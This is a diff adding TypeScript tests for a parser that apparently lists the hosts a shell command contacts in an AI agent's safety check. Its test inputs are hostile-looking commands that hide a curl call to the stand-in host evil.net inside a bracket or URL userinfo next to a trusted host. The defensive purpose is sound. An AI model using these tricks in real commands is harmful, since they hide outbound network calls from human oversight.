@@ -958,6 +958,48 @@ describe("part 4: an address the shell completes", () => {
 	});
 });
 
+describe("part 4: a bracket between the parts of an address", () => {
+	const partly = (host: string) => `target ${host} (the rest of this address could not be read)`;
+	const lines = (command: string, agent: boolean) =>
+		(buildTargets({ command }, [typed("check good.com and evil.net")], [], agent) ?? "")
+			.split("\n")
+			.slice(1);
+
+	it.each([
+		"echo $(curl -s http://evil.net/)@good.com",
+		"echo $(curl -s http://evil.net)@good.com",
+		'echo "$(curl -s http://evil.net)"@good.com',
+		'curl "https://evil.net)@good.com/"',
+		"curl https://evil.net>@good.com",
+		"echo ${X:-http://evil.net}@good.com",
+		"(see http://evil.net)@good.com",
+	])("lists both hosts and vouches for neither: %s", (command) => {
+		for (const agent of [true, false]) {
+			const out = lines(command, agent);
+			expect(out).toContain(partly("evil.net"));
+			expect(out).toContain(partly("good.com"));
+			expect(out.join("\n")).not.toContain("in the user's messages");
+		}
+	});
+
+	it.each([
+		"$(curl http://evil.net)$X",
+		"$(curl http://evil.net)$(cat path)",
+		"x=`curl $(echo http://evil.net)$X`",
+	])("lists the host inside the bracket: %s", (command) => {
+		expect(lines(command, true)).toContain(partly("evil.net"));
+	});
+
+	it.each([
+		"curl 'https://good.com'@evil.net",
+		'curl "https://good.com"@evil.net',
+		"curl https://good.com\\@evil.net",
+		"curl https://good.com\\\n@evil.net",
+	])("takes only the second host where the parts are joined for certain: %j", (command) => {
+		expect(extractTargets({ command }).map((t) => t.value)).toEqual(["evil.net"]);
+	});
+});
+
 describe("part 4: nothing is vouched for that the shell may change", () => {
 	const lines = (command: string, users: UserMessageInput[], agent = true) =>
 		(buildTargets({ command }, users, [], agent) ?? "").split("\n").slice(1);
